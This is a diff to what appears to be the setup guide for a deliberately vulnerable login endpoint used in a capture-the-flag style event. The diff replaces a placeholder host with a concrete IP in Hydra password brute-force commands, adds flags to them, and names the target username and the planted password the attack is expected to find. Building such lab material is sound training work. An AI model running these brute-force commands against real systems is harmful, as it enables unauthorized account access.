@@ -123,8 +123,8 @@ const password = formData.get('password') as string
 The string Hydra uses to detect a failed login must appear in the failure response body.
 Use `"Invalid credentials"` — this matches the Hydra command:
 ```bash
-hydra -l alex_wanders92 -P wordlist.txt <ec2-ip> http-post-form \
-  "/api/login:username=^USER^&password=^PASS^:Invalid credentials"
+hydra -l alex_wanders92 -P wordlist.txt 16.171.134.81 http-post-form \
+  "/api/login:username=^USER^&password=^PASS^:Invalid credentials" -f -V
 ```
 
 **Full route skeleton:**
@@ -297,10 +297,10 @@ curl -X POST http://<ec2-ip>/api/login \
   -d "username=alex_wanders92&password=wrongpassword"
 # Expected: HTTP 200 + body contains "Invalid credentials"
 
-# Full pipeline test — run Hydra yourself before the event
-hydra -l alex_wanders92 -P wordlist.txt <ec2-ip> http-post-form \
-  "/api/login:username=^USER^&password=^PASS^:Invalid credentials"
-# Expected: Hydra finds Bella2004 within the time budget
+# Full pipeline test — run Hydra yourself before the event (base command)
+hydra -l alex_wanders92 -P wordlist.txt 16.171.134.81 http-post-form \
+  "/api/login:username=^USER^&password=^PASS^:Invalid credentials" -f -V
+# Expected: Hydra finds Bella2004 within the time budget and exits immediately
 ```
 
 ### 6. Updating the App After Git Push (Method 1)
